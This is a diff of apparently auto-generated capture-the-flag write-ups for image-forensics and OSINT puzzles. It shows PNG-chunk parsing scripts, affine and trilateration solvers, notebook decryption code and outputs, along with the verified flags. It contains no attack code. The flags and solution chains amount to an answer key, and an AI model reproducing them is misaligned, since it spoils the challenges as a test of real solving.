+### Step 3: Inspect the image for additional embedded information.
+The recorded checks included metadata inspection, a `binwalk` scan, and an empty-passphrase `steghide` attempt. No additional embedded content was reported. The image analysis also reported no data after the JPEG end-of-image marker.
+
+*Output (solver-output.txt):*
 ```text
 === QR CODE ANALYSIS ===
 Decoder: OpenCV QRCodeDetector
@@ -10465,9 +10562,21 @@ Payment performed: NO
 BYPASS_CTF{make.me.richh@fam}
 ```
 
-## Evidence & Screenshots
-- Image Metadata Inspection (`./evidence/greedy-admins/01-image-metadata-inspection.png`)
-- Qr Decoding Flag (`./evidence/greedy-admins/02-qr-decoding-flag.png`)
+### Step 4: Apply the name clue.
+The family-name component `singh` and its following separator were removed. The remaining handle was preserved without other changes:
+
+*Output (Step Output):*
+```text
+make.me.richh@fam
+```
+
+### Step 5: Construct the flag candidate.
+Using the challenge's specified flag format:
+
+*Output (Step Output):*
+```text
+BYPASS_CTF{make.me.richh@fam}
+```
 
 ## Verified Flag
 ```text
@@ -10475,7 +10584,7 @@ BYPASS_CTF{make.me.richh@fam}
 ```
 
 ## Takeaway
-Deterministic verification across all OSINT layers recovered Greedy Admins.
+Deterministic verification across all OSINT stages recovered Greedy Admins.
 
 ---
 
@@ -10492,18 +10601,133 @@ Deterministic verification across all OSINT layers recovered Greedy Admins.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/jacksons-lost-patrol)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 
 
-## Core Mechanism / Vulnerability / Math
-Jackson's Lost Patrol embeds a three-stage cartographic puzzle inside an outer PNG container (Jacksons_Lost_Patrol.png). Rather than manually inspecting pixel tiles, an approach-first methodology treats each stage as a mathematically verifiable recovery gate: Stage 1 (Affine Panels & caPT): Extract the Survey tEXt JSON and caPT ciphertext chunk; invert six 31×31 affine-scrambled panels (mod 31) via anchor colors, match 54 sightings under D4, and decrypt inner.png (1910×1280).
+**Core Mechanism:** Jackson's Lost Patrol embeds a three-stage cartographic puzzle inside an outer PNG container (Jacksons_Lost_Patrol.png). Rather than manually inspecting pixel tiles, an approach-first methodology treats each stage as a mathematically verifiable recovery gate: Stage 1 (Affine Panels & caPT): Extract the Survey tEXt JSON and caPT ciphertext chunk; invert six 31×31 affine-scrambled panels (mod 31) via anchor colors, match 54 sightings under D4, and decrypt inner.png (1910×1280).
 
-## Step-by-Step Execution
-1. Jackson's Lost Patrol: Approach-First Cartographic & Cryptographic Forensics: Modular Affine Panel Calibration, D4 Plate-to-Atlas Alignment & 16-Bulletin Chained aSTr Decryption
-2. Step-by-Step Technical Walkthrough: 3.1 Stage 1 — Survey tEXt Chunk, Affine Panels (mod 31) & caPT Decryption Parsing PNG chunks in Jacksons_Lost_Patrol.png reveals a Survey tEXt JSON chunk and a binary caPT archive.
+## Chronological Investigation & Execution
+### Step 1: Jackson's Lost Patrol
+Approach-First Cartographic & Cryptographic Forensics: Modular Affine Panel Calibration, D4 Plate-to-Atlas Alignment & 16-Bulletin Chained aSTr Decryption
 
-## Scripts & Terminal Output Proof
-### `solve_stage1.py`
+*Script (`inspect_inner.py`):*
+```python
+import struct, json, hashlib, zlib
+from PIL import Image
+
+p = r"D:\CTF\BypassCTF\jacksons_lost_patrol\inner.png"
+data = open(p, "rb").read()
+pos = 8
+field_rec = None
+arch_rec = None
+astrs = []
+while pos < len(data):
+    ln = struct.unpack(">I", data[pos:pos+4])[0]
+    ctype = data[pos+4:pos+8]
+    cdata = data[pos+8:pos+8+ln]
+    if ctype == b"tEXt":
+        k, v = cdata.split(b"\x00", 1)
+        if k == b"field-record": field_rec = json.loads(v.decode())
+        elif k == b"archive-record": arch_rec = json.loads(v.decode())
+    elif ctype == b"aSTr":
+        seq = struct.unpack(">I", cdata[:4])[0]
+        astrs.append((seq, cdata[4:]))
+    elif ctype == b"IEND":
+        break
+    pos += 12 + ln
+
+print("field-record:", field_rec)
+print("archive-record:", arch_rec)
+print("aSTr seqs:", [s for s, _ in astrs])
+
+# Step 1: Solve the 6-plate coordinates in units of 14 (ignore bad [0,4,921])
+pairs = [(a, b, d2 // 196) for a, b, d2 in field_rec["range2"] if d2 % 196 == 0]
+dmap = {}
+for a, b, d in pairs:
+    dmap[(a, b)] = dmap[(b, a)] = d
+print("Good pairs (divided by 196):", pairs)
+
+# Place A=(0,0), B=(1,0) since AB=1!
+pts = {0: (0, 0), 1: (1, 0)}
+# Find all (x, y) for each remaining point 2,3,4,5 matching known distances to already placed
+def solve_pts(order):
+    sols = []
+    def bt(i):
+        if i == len(order):
+            sols.append(dict(pts))
+            return
+        u = order[i]
+        # Candidate points around (0,0) with distance^2 <= 45
+        for x in range(-8, 9):
+            for y in range(-8, 9):
+                ok = True
+                for v, (vx, vy) in pts.items():
+                    if (u, v) in dmap:
+                        if (x - vx)**2 + (y - vy)**2 != dmap[(u, v)]:
+                            ok = False
+                            break
+                if ok:
+                    pts[u] = (x, y)
+                    bt(i + 1)
+                    del pts[u]
+    bt(0)
+    return sols
+
+sols = solve_pts([2, 3, 4, 5])
+print(f"Found {len(sols)} lattice embeddings (up to y-reflection):")
+for s in sols:
+    print(" ", {chr(65+k): v for k, v in sorted(s.items())})
+
+# Also check the true AE distance^2 * 196!
+s = sols[0]
+ae = ((s[0][0] - s[4][0])**2 + (s[0][1] - s[4][1])**2) * 196
+print(f"True AE squared dist = {ae} (printed bad value was 921)")
+
+# Step 2: Check how the B32 dispatch is encoded on the 6 plates!
+# Notice in inner.png:
+#   A..F plates have colored cells: pale green/teal/yellow/tan with numbered boxes 01..16!
+#   And the atlas is 96x90? Wait: let's check the EXACT pixel grid of the ATLAS and the 6 PLATES!
+im = Image.open(p).convert("RGB")
+px = im.load()
+
+# Crop ATLAS (left side) and PLATE A..F? Let's inspect pixel colors at atlas[35,90,10,96] and plate[0]=[1020,112,25,11]
+# Wait: [35, 90, 10, 96] -> x0=35, y0=90, cell_size=10, cols=96 (so width=960, x=35..995!)
+print("\nAtlas pixel check: x0=35, y0=90, cell=10, 96 cols -> x_end =", 35 + 96*10)
+# Check how tall the atlas is: rows 90..1200? Let's measure row height!
+# Crop row 0 of atlas and check repeating vertical structure
+row_bg = [px[35, y] for y in range(85, 1250)]
+# Print first transition colors in y=85..120
+# Also check exact bbox of Plate A (x0=1020, y0=112, cell_w=25? no, 11x25!)
+ax, ay, aw, ah = field_rec["plates"][0]
+print(f"Plate A: x0={ax}, y0={ay}, params={aw},{ah}")
+# Find right/bottom extent of Plate A (non-cream background)
+bg = px[1000, 100]
+print("Paper bg color:", bg)
+for dx in range(240, 290):
+    if px[ax + dx, ay + 5] == bg:
+        print("Plate A right edge dx =", dx)
+        break
+for dy in range(240, 310):
+    if px[ax + 5, ay + dy] == bg:
+        print("Plate A bottom edge dy =", dy)
+        break
+
+# Save zoomed crops of Plate A and a slice of Atlas to check visually if needed
+# Find cell size of Plate A: 11x25!
+# 250 / 25 = 10? 275 / 25 = 11!
+print("Also check Plate A top-left corner colors:")
+for dy in range(0, 30):
+    # find first non-border
+    pass
+# Check horizontal grid lines in Plate A
+nonbg_x = [dx for dx in range(275) if px[ax + dx, ay] != bg]
+print(f"Plate A non-bg x count in row 0: {len(nonbg_x)}, max={max(nonbg_x)}")
+```
+
+### Step 2: Step-by-Step Technical Walkthrough
+3.1 Stage 1 — Survey tEXt Chunk, Affine Panels (mod 31) & caPT Decryption Parsing PNG chunks in Jacksons_Lost_Patrol.png reveals a Survey tEXt JSON chunk and a binary caPT archive.
+
+*Script (`solve_stage1.py`):*
 ```python
 import json, struct, hashlib, hmac, zlib
 from PIL import Image
@@ -10649,217 +10873,6 @@ with open(out_path, "wb") as f:
 print(f"Saved {out_path}")
 ```
 
-### `solve_dispatch.py`
-```python
-import json, struct, itertools
-from PIL import Image, ImageDraw
-
-p = r"D:\CTF\BypassCTF\jacksons_lost_patrol\inner.png"
-data = open(p, "rb").read()
-pos = 8
-field_rec = None
-while pos < len(data):
-    ln = struct.unpack(">I", data[pos:pos+4])[0]
-    ctype = data[pos+4:pos+8]
-    cdata = data[pos+8:pos+8+ln]
-    if ctype == b"tEXt" and cdata.startswith(b"field-record\x00"):
-        field_rec = json.loads(cdata.split(b"\x00", 1)[1].decode())
-        break
-    pos += 12 + ln
-
-cands = [
-    [(30, 2, False, 2), (30, 16, False, 2), (30, 44, False, 2)],  # A
-    [(16, 2, False, 2), (2, 44, False, 2), (44, 72, False, 2)],   # B
-    [(58, 16, True, 0), (58, 58, True, 0), (2, 72, True, 0)],     # C
-    [(58, 2, False, 1), (2, 30, False, 1), (16, 44, False, 1)],   # D
-    [(30, 30, True, 1), (44, 44, True, 1), (72, 44, True, 1)],    # E
-    [(72, 2, True, 1), (72, 16, True, 1), (44, 58, True, 1)],     # F
-]
-
-# Find unique combination matching >= 14 of 15 distances!
-matches = []
-for combo in itertools.product(*cands):
-    ok = 0
-    bad = []
-    for a, b, exp in field_rec["range2"]:
-        dx = combo[a][0] - combo[b][0]
-        dy = combo[a][1] - combo[b][1]
-        got = dx*dx + dy*dy
-        if got == exp:
-            ok += 1
-        else:
-            bad.append((chr(65+a)+chr(65+b), got, exp))
-    if ok >= 14:
-        matches.append((ok, combo, bad))
-
-print(f"Found {len(matches)} unique valid plate placement(s):")
-for ok, combo, bad in matches:
-    print(f"  matches={ok}/15, bad={bad}")
-    for i, c in enumerate(combo):
-        print(f"    Plate {chr(65+i)}: atlas=({c[0]:2d}, {c[1]:2d}), flip={c[2]}, k={c[3]}")
-
-_, best_combo, _ = matches[0]
-im = Image.open(p).convert("RGB")
-px = im.load()
-
-def d4_vars(G):
-    res = []
-    for flip in (False, True):
-        a = [row[::-1] for row in G] if flip else [row[:] for row in G]
-        for k in range(4):
-            res.append((flip, k, a))
-            n = len(a)
-            a = [[a[n - 1 - c][r] for c in range(n)] for r in range(n)]
-    return res
-
-# For each plate, build a zoomed contact sheet of its labeled cells side-by-side with the corresponding 10x10 Atlas character cell!
-# Save to D:\CTF\BypassCTF\jacksons_lost_patrol\dispatch_sheet.png
-ax, ay, ac, an = field_rec["atlas"]
-sheet = Image.new("RGB", (17 * 60, 6 * 60), (245, 240, 220))
-draw = ImageDraw.Draw(sheet)
-
-for pi, (px0, py0, pc, pn) in enumerate(field_rec["plates"]):
-    x0, y0, flip, k = best_combo[pi]
-    coords = [[(r, c) for c in range(pn)] for r in range(pn)]
-    for f, kk, V in d4_vars(coords):
-        if (f, kk) == (flip, k):
-            orig_to_atlas = {V[dy][dx]: (x0 + dx, y0 + dy) for dy in range(pn) for dx in range(pn)}
-            break
-    labeled = []
-    for r in range(pn):
-        for c in range(pn):
-            rgb = px[px0 + c*pc + 2, py0 + r*pc + 2]
-            if any(px[px0 + c*pc + dx, py0 + r*pc + dy] != rgb for dy in range(6, 19) for dx in range(6, 19)):
-                labeled.append((r, c, orig_to_atlas[(r, c)]))
-    print(f"\nPlate {chr(65+pi)} ({len(labeled)} labeled cells):")
-    for idx, (r, c, (atx, aty)) in enumerate(labeled):
-        # Crop 25x25 plate cell (shows number 01..16) -> paste at (idx*60, pi*60)
-        pcell = im.crop((px0 + c*pc, py0 + r*pc, px0 + (c+1)*pc, py0 + (r+1)*pc))
-        # Crop 10x10 atlas cell (3x nearest = 30x30) -> paste below it!
-        acell = im.crop((ax + atx*ac, ay + aty*ac, ax + (atx+1)*ac, ay + (aty+1)*ac)).resize((30, 30), Image.NEAREST)
-        sheet.paste(pcell, (idx * 60 + 2, pi * 60 + 2))
-        sheet.paste(acell, (idx * 60 + 2, pi * 60 + 28))
-        print(f"  {chr(65+pi)}[{idx:2d}] plate=({r:2d},{c:2d}) -> atlas=({atx:2d},{aty:2d})")
-
-out_sheet = r"D:\CTF\BypassCTF\jacksons_lost_patrol\dispatch_sheet.png"
-sheet.save(out_sheet)
-print(f"\nSaved {out_sheet}")
-```
-
-### `inspect_inner.py`
-```python
-import struct, json, hashlib, zlib
-from PIL import Image
-
-p = r"D:\CTF\BypassCTF\jacksons_lost_patrol\inner.png"
-data = open(p, "rb").read()
-pos = 8
-field_rec = None
-arch_rec = None
-astrs = []
-while pos < len(data):
-    ln = struct.unpack(">I", data[pos:pos+4])[0]
-    ctype = data[pos+4:pos+8]
-    cdata = data[pos+8:pos+8+ln]
-    if ctype == b"tEXt":
-        k, v = cdata.split(b"\x00", 1)
-        if k == b"field-record": field_rec = json.loads(v.decode())
-        elif k == b"archive-record": arch_rec = json.loads(v.decode())
-    elif ctype == b"aSTr":
-        seq = struct.unpack(">I", cdata[:4])[0]
-        astrs.append((seq, cdata[4:]))
-    elif ctype == b"IEND":
-        break
-    pos += 12 + ln
-
-print("field-record:", field_rec)
-print("archive-record:", arch_rec)
-print("aSTr seqs:", [s for s, _ in astrs])
-
-# Step 1: Solve the 6-plate coordinates in units of 14 (ignore bad [0,4,921])
-pairs = [(a, b, d2 // 196) for a, b, d2 in field_rec["range2"] if d2 % 196 == 0]
-dmap = {}
-for a, b, d in pairs:
-    dmap[(a, b)] = dmap[(b, a)] = d
-print("Good pairs (divided by 196):", pairs)
-
-# Place A=(0,0), B=(1,0) since AB=1!
-pts = {0: (0, 0), 1: (1, 0)}
-# Find all (x, y) for each remaining point 2,3,4,5 matching known distances to already placed
-def solve_pts(order):
-    sols = []
-    def bt(i):
-        if i == len(order):
-            sols.append(dict(pts))
-            return
-        u = order[i]
-        # Candidate points around (0,0) with distance^2 <= 45
-        for x in range(-8, 9):
-            for y in range(-8, 9):
-                ok = True
-                for v, (vx, vy) in pts.items():
-                    if (u, v) in dmap:
-                        if (x - vx)**2 + (y - vy)**2 != dmap[(u, v)]:
-                            ok = False
-                            break
-                if ok:
-                    pts[u] = (x, y)
-                    bt(i + 1)
-                    del pts[u]
-    bt(0)
-    return sols
-
-sols = solve_pts([2, 3, 4, 5])
-print(f"Found {len(sols)} lattice embeddings (up to y-reflection):")
-for s in sols:
-    print(" ", {chr(65+k): v for k, v in sorted(s.items())})
-
-# Also check the true AE distance^2 * 196!
-s = sols[0]
-ae = ((s[0][0] - s[4][0])**2 + (s[0][1] - s[4][1])**2) * 196
-print(f"True AE squared dist = {ae} (printed bad value was 921)")
-
-# Step 2: Check how the B32 dispatch is encoded on the 6 plates!
-# Notice in inner.png:
-#   A..F plates have colored cells: pale green/teal/yellow/tan with numbered boxes 01..16!
-#   And the atlas is 96x90? Wait: let's check the EXACT pixel grid of the ATLAS and the 6 PLATES!
-im = Image.open(p).convert("RGB")
-px = im.load()
-
-# Crop ATLAS (left side) and PLATE A..F? Let's inspect pixel colors at atlas[35,90,10,96] and plate[0]=[1020,112,25,11]
-# Wait: [35, 90, 10, 96] -> x0=35, y0=90, cell_size=10, cols=96 (so width=960, x=35..995!)
-print("\nAtlas pixel check: x0=35, y0=90, cell=10, 96 cols -> x_end =", 35 + 96*10)
-# Check how tall the atlas is: rows 90..1200? Let's measure row height!
-# Crop row 0 of atlas and check repeating vertical structure
-row_bg = [px[35, y] for y in range(85, 1250)]
-# Print first transition colors in y=85..120
-# Also check exact bbox of Plate A (x0=1020, y0=112, cell_w=25? no, 11x25!)
-ax, ay, aw, ah = field_rec["plates"][0]
-print(f"Plate A: x0={ax}, y0={ay}, params={aw},{ah}")
-# Find right/bottom extent of Plate A (non-cream background)
-bg = px[1000, 100]
-print("Paper bg color:", bg)
-for dx in range(240, 290):
-    if px[ax + dx, ay + 5] == bg:
-        print("Plate A right edge dx =", dx)
-        break
-for dy in range(240, 310):
-    if px[ax + 5, ay + dy] == bg:
-        print("Plate A bottom edge dy =", dy)
-        break
-
-# Save zoomed crops of Plate A and a slice of Atlas to check visually if needed
-# Find cell size of Plate A: 11x25!
-# 250 / 25 = 10? 275 / 25 = 11!
-print("Also check Plate A top-left corner colors:")
-for dy in range(0, 30):
-    # find first non-border
-    pass
-# Check horizontal grid lines in Plate A
-nonbg_x = [dx for dx in range(275) if px[ax + dx, ay] != bg]
-print(f"Plate A non-bg x count in row 0: {len(nonbg_x)}, max={max(nonbg_x)}")
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{7h3_5n0w_k3p7_0ur_53cr37}
@@ -10883,24 +10896,105 @@ Systematic OSINT analysis and verification resolved Jackson's Lost Patrol (OSINT
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Overlook%20Milepost)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 `Overlook_Milepost.png` is a 148×37 PNG containing four adjacent 37×37 pixel charts plus a 168,789-byte `tEXt` metadata chunk named `Survey`. Solving the four charts yields a SHA-256 native token that unlocks the first page of a 20-page encrypted chain (`notebook`). Each decrypted JSON note presents a self-contained combinatorial, geometric, or data-recovery problem whose exact canonical answer string derives the key for the next page. Page 20 decrypts to the literal flag.
 
 1. Initial chat uploads were 4,958-byte baseline JPEGs (148×37, 4:2:0 subsampling, `EOI` at byte 4956, zero trailing bytes, no EXIF/APP/COM segments). Upscaling and RGB difference channels (`G−R`, `B−R`, `G−B`) showed only mottled green/blue/beige pixels with JPEG DCT/subsampling artifacts. 2. Inspecting the unmodified file `Overlook_Milepost.png` revealed four PNG chunks: 3. The `tEXt` chunk key was `Survey` and contained a JSON document with top-level keys:
 
-## Core Mechanism / Vulnerability / Math
-- Stage 0 (Map & Token): Each of the 4 adjacent 37×37 charts maps logical coordinates `(x, y)` to physical pixel coordinates `(X, Y)` via an unknown invertible affine transformation modulo 37. Each chart lists 6 logical landmark coordinates corresponding in order to the 6 colors in `landmark_palette`. Each chart also has 7 range observations giving 6 squared Euclidean distances to those landmarks, with exactly one erroneous reading per observation. Finding the unique non-landmark integer cell matching 5 of 6 distances, transforming it to physical `(X, Y)`, and mapping its RGB pixel to `legend` yields 28 rows `[chart, x, y, terrain_index]`.
+**Core Mechanism:** - **Stage 0 (Map & Token):** Each of the 4 adjacent 37×37 charts maps logical coordinates `(x, y)` to physical pixel coordinates `(X, Y)` via an unknown invertible affine transformation modulo 37. Each chart lists 6 logical landmark coordinates corresponding in order to the 6 colors in `landmark_palette`. Each chart also has 7 range observations giving 6 squared Euclidean distances to those landmarks, with exactly one erroneous reading per observation.
 
-## Step-by-Step Execution
-1. 1. Overlook Milepost: Points: 100 Author: `jasuskixd`
-2. Challenge Overview: `Overlook_Milepost.png` is a 148×37 PNG containing four adjacent 37×37 pixel charts plus a 168,789-byte `tEXt` metadata chunk named `Survey`.
-3. Initial Observations: 1. Initial chat uploads were 4,958-byte baseline JPEGs (148×37, 4:2:0 subsampling, `EOI` at byte 4956, zero trailing bytes, no EXIF/APP/COM segments).
-4. Technical Analysis: - Stage 0 (Map & Token): Each of the 4 adjacent 37×37 charts maps logical coordinates `(x, y)` to physical pixel coordinates `(X, Y)` via an unknown invertible affine transformation modulo 37.
-5. Solution Walkthrough: Step 1: Extract the `Survey` PNG metadata chunk Inspected the PNG chunk layout and dumped the `Survey` `tEXt` payload to `scratch/survey.json`.
-6. Solution Script / Proof of Concept: Reusable notebook decryption helper (`scratch/nb.py`): Complete canonical answer chain recovered in this session: - Token: `011ad8c366afd515512cab0d31934918d279db7b5ce3141e04681df91cb25850` - Answer 1:...
+## Chronological Investigation & Execution
+### Step 1: 1. Overlook Milepost
+**Points:** 100 **Author:** `jasuskixd`
 
-## Scripts & Terminal Output Proof
-### `solve_map.py`
+*Script (`inspect_artifact.py`):*
+```python
+import struct
+import json
+import hashlib
+import zlib
+from pathlib import Path
+from PIL import Image
+
+p = Path("Overlook_Milepost.png")
+raw = p.read_bytes()
+
+assert raw[:8] == b"\x89PNG\r\n\x1a\n"
+
+im = Image.open(p)
+
+print("=== OVERLOOK MILEPOST ===")
+print("File:",p.name)
+print("Size:",len(raw),"bytes")
+print("SHA256:",hashlib.sha256(raw).hexdigest())
+print("Dimensions:",im.width,"x",im.height)
+print("Color mode:",im.mode)
+
+i = 8
+survey = None
+count = 0
+
+print("\n=== PNG CHUNK ANALYSIS ===")
+
+while i < len(raw):
+    n = struct.unpack(">I",raw[i:i+4])[0]
+    kind = raw[i+4:i+8]
+    data = raw[i+8:i+8+n]
+    crc = struct.unpack(">I",raw[i+8+n:i+12+n])[0]
+
+    assert zlib.crc32(kind+data)&0xffffffff == crc
+
+    print(f"{kind.decode():5s}: {n:6d} bytes | CRC32 OK")
+    count += 1
+
+    if kind == b"tEXt":
+        key,value = data.split(b"\x00",1)
+
+        if key == b"Survey":
+            survey = json.loads(value)
+
+    i += n+12
+
+    if kind == b"IEND":
+        break
+
+assert survey is not None
+
+print("Total chunks:",count)
+print("Trailing bytes:",len(raw)-i)
+
+print("\n=== HIDDEN SURVEY METADATA ===")
+print("Metadata key: Survey")
+print("Charts:",len(survey["charts"]))
+print("Chart width:",survey["chart_width"])
+print("Terrain colors:",len(survey["legend"]))
+print("Landmark colors:",len(survey["landmark_palette"]))
+
+nb = survey["notebook"]
+
+print("\n=== ENCRYPTED NOTEBOOK ===")
+print("Pages:",len(nb["pages"]))
+print("Salt:",nb["salt"])
+print("Keystream: HMAC-SHA256")
+print("Compression: zlib")
+print("Integrity: SHA256")
+
+out = Path("replay")
+out.mkdir(exist_ok=True)
+
+(out/"survey.json").write_text(
+    json.dumps(survey,indent=2)
+)
+
+print("Survey extraction: SUCCESS")
+```
+
+- Screenshot: Png Survey Metadata (`./evidence/overlook-milepost/01-png-survey-metadata.png`)
+
+### Step 2: Challenge Overview
+`Overlook_Milepost.png` is a 148×37 PNG containing four adjacent 37×37 pixel charts plus a 168,789-byte `tEXt` metadata chunk named `Survey`.
+
+*Script (`solve_map.py`):*
 ```python
 import json
 import hashlib
@@ -11049,117 +11143,7 @@ print(token)
 (out/"native_token.txt").write_text(token)
 ```
 
-### `inspect_artifact.py`
-```python
-import struct
-import json
-import hashlib
-import zlib
-from pathlib import Path
-from PIL import Image
-
-p = Path("Overlook_Milepost.png")
-raw = p.read_bytes()
-
-assert raw[:8] == b"\x89PNG\r\n\x1a\n"
-
-im = Image.open(p)
-
-print("=== OVERLOOK MILEPOST ===")
-print("File:",p.name)
-print("Size:",len(raw),"bytes")
-print("SHA256:",hashlib.sha256(raw).hexdigest())
-print("Dimensions:",im.width,"x",im.height)
-print("Color mode:",im.mode)
-
-i = 8
-survey = None
-count = 0
-
-print("\n=== PNG CHUNK ANALYSIS ===")
-
-while i < len(raw):
-    n = struct.unpack(">I",raw[i:i+4])[0]
-    kind = raw[i+4:i+8]
-    data = raw[i+8:i+8+n]
-    crc = struct.unpack(">I",raw[i+8+n:i+12+n])[0]
-
-    assert zlib.crc32(kind+data)&0xffffffff == crc
-
-    print(f"{kind.decode():5s}: {n:6d} bytes | CRC32 OK")
-    count += 1
-
-    if kind == b"tEXt":
-        key,value = data.split(b"\x00",1)
-
-        if key == b"Survey":
-            survey = json.loads(value)
-
-    i += n+12
-
-    if kind == b"IEND":
-        break
-
-assert survey is not None
-
-print("Total chunks:",count)
-print("Trailing bytes:",len(raw)-i)
-
-print("\n=== HIDDEN SURVEY METADATA ===")
-print("Metadata key: Survey")
-print("Charts:",len(survey["charts"]))
-print("Chart width:",survey["chart_width"])
-print("Terrain colors:",len(survey["legend"]))
-print("Landmark colors:",len(survey["landmark_palette"]))
-
-nb = survey["notebook"]
-
-print("\n=== ENCRYPTED NOTEBOOK ===")
-print("Pages:",len(nb["pages"]))
-print("Salt:",nb["salt"])
-print("Keystream: HMAC-SHA256")
-print("Compression: zlib")
-print("Integrity: SHA256")
-
-out = Path("replay")
-out.mkdir(exist_ok=True)
-
-(out/"survey.json").write_text(
-    json.dumps(survey,indent=2)
-)
-
-print("Survey extraction: SUCCESS")
-```
-
-### `nb.py`
-```python
-import json, hashlib, hmac, struct, base64, zlib
-from pathlib import Path
-
-SCRATCH = Path(__file__).resolve().parent
-SURVEY = json.load(open(SCRATCH / 'survey.json'))
-SALT = bytes.fromhex(SURVEY['notebook']['salt'])
-PAGES = SURVEY['notebook']['pages']
-
-def decrypt_page(n, prev_answer):
-    page = PAGES[n-1]
-    assert page['number'] == n
-    key = hashlib.sha256(prev_answer.encode('utf-8') + SALT).digest()
-    body = base64.b64decode(page['body'])
-    stream = bytearray()
-    counter = 0
-    while len(stream) < len(body):
-        stream.extend(hmac.new(key, struct.pack('>HI', n, counter), hashlib.sha256).digest())
-        counter += 1
-    raw = bytes(b ^ s for b, s in zip(body, stream))
-    plain = zlib.decompress(raw)
-    assert hashlib.sha256(plain).hexdigest() == page['sha256'], f"sha256 mismatch on page {n}"
-    txt = plain.decode('utf-8')
-    (SCRATCH / f'page{n}.txt').write_text(txt)
-    return txt
-```
-
-### inspection-output.txt
+*Output (inspection-output.txt):*
 ```text
 === OVERLOOK MILEPOST ===
 File: Overlook_Milepost.png
@@ -11192,7 +11176,40 @@ Integrity: SHA256
 Survey extraction: SUCCESS
 ```
 
-### map-output.txt
+- Screenshot: Affine Trilateration Token (`./evidence/overlook-milepost/02-affine-trilateration-token.png`)
+
+### Step 3: Initial Observations
+1. Initial chat uploads were 4,958-byte baseline JPEGs (148×37, 4:2:0 subsampling, `EOI` at byte 4956, zero trailing bytes, no EXIF/APP/COM segments).
+
+*Script (`nb.py`):*
+```python
+import json, hashlib, hmac, struct, base64, zlib
+from pathlib import Path
+
+SCRATCH = Path(__file__).resolve().parent
+SURVEY = json.load(open(SCRATCH / 'survey.json'))
+SALT = bytes.fromhex(SURVEY['notebook']['salt'])
+PAGES = SURVEY['notebook']['pages']
+
+def decrypt_page(n, prev_answer):
+    page = PAGES[n-1]
+    assert page['number'] == n
+    key = hashlib.sha256(prev_answer.encode('utf-8') + SALT).digest()
+    body = base64.b64decode(page['body'])
+    stream = bytearray()
+    counter = 0
+    while len(stream) < len(body):
+        stream.extend(hmac.new(key, struct.pack('>HI', n, counter), hashlib.sha256).digest())
+        counter += 1
+    raw = bytes(b ^ s for b, s in zip(body, stream))
+    plain = zlib.decompress(raw)
+    assert hashlib.sha256(plain).hexdigest() == page['sha256'], f"sha256 mismatch on page {n}"
+    txt = plain.decode('utf-8')
+    (SCRATCH / f'page{n}.txt').write_text(txt)
+    return txt
+```
+
+*Output (map-output.txt):*
 ```text
 === MODULAR AFFINE CALIBRATION ===
 Field: F37
@@ -11232,10 +11249,56 @@ Canonical rows: 28
 ... (output truncated; see full log in repo)
 ```
 
-## Evidence & Screenshots
-- Png Survey Metadata (`./evidence/overlook-milepost/01-png-survey-metadata.png`)
-- Affine Trilateration Token (`./evidence/overlook-milepost/02-affine-trilateration-token.png`)
-- Notebook Replay Final Flag (`./evidence/overlook-milepost/03-notebook-replay-final-flag.png`)
+- Screenshot: Notebook Replay Final Flag (`./evidence/overlook-milepost/03-notebook-replay-final-flag.png`)
+
+### Step 4: Technical Analysis
+- **Stage 0 (Map & Token):** Each of the 4 adjacent 37×37 charts maps logical coordinates `(x, y)` to physical pixel coordinates `(X, Y)` via an unknown invertible affine transformation modulo 37.
+
+*Output (solver-output.txt):*
+```text
+=== OVERLOOK MILEPOST NOTEBOOK ===
+Mode: recorded-answer cryptographic replay
+Native token: independently recovered
+Canonical answers: 19
+Keystream: HMAC-SHA256
+Compression: zlib
+Integrity: SHA256
+
+Page 01: SHA256 VERIFIED
+Page 02: SHA256 VERIFIED
+Page 03: SHA256 VERIFIED
+Page 04: SHA256 VERIFIED
+Page 05: SHA256 VERIFIED
+Page 06: SHA256 VERIFIED
+Page 07: SHA256 VERIFIED
+Page 08: SHA256 VERIFIED
+Page 09: SHA256 VERIFIED
+Page 10: SHA256 VERIFIED
+Page 11: SHA256 VERIFIED
+Page 12: SHA256 VERIFIED
+Page 13: SHA256 VERIFIED
+Page 14: SHA256 VERIFIED
+Page 15: SHA256 VERIFIED
+Page 16: SHA256 VERIFIED
+Page 17: SHA256 VERIFIED
+Page 18: SHA256 VERIFIED
+Page 19: SHA256 VERIFIED
+Page 20: SHA256 VERIFIED
+
+=== VERIFICATION SUMMARY ===
+Intermediate pages: 19/19
+Terminal page: VERIFIED
+Total pages decrypted: 20/20
+Final SHA256: a1f5386b4fdae52edafaa2c8d9ed631ab53939ff4ed047d1585568a91d5b54a1
+
+... (output truncated; see full log in repo)
+```
+
+### Step 5: Solution Walkthrough
+Step 1: Extract the `Survey` PNG metadata chunk Inspected the PNG chunk layout and dumped the `Survey` `tEXt` payload to `scratch/survey.json`.
+
+### Step 6: Solution Script / Proof of Concept
+Reusable notebook decryption helper (`scratch/nb.py`): Complete canonical answer chain recovered in this session: - **Token:** `011ad8c366afd515512cab0d31934918d279db7b5ce3141e04681df91cb25850` - **Answer 1:**...
 
 ## Verified Flag
 ```text
@@ -11243,7 +11306,7 @@ BYPASS_CTF{7h3_r04d_83nd5_70w4rd_h0m3}
 ```
 
 ## Takeaway
-Deterministic verification across all OSINT layers recovered Overlook Milepost.
+Deterministic verification across all OSINT stages recovered Overlook Milepost.
 
 ---
 
@@ -11260,19 +11323,18 @@ Deterministic verification across all OSINT layers recovered Overlook Milepost.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Sable%20Waypoint)
 
-## Challenge Overview & Triage
-Sable Waypoint is a two-stage puzzle disguised as a regional survey image: 1. Stage 1 (Visual Atlas & Plate Alignment): Six rotated/reflected `11×11` colored sub-plates (`A`–`F`) contain numbered waypoints (`01`–`16`). Matching each plate against a `96×96` colored character Atlas yields 3 candidate placements per plate (1 true location + 2 decoys). Disambiguating with the supplied squared Euclidean distance table (`SURVEY R2 - 1 BAD`) recovers a 92-character Base32 string that decodes to a 57-byte `DISPATCH-...` key. 2.
+## Triage & Core Vulnerability Summary
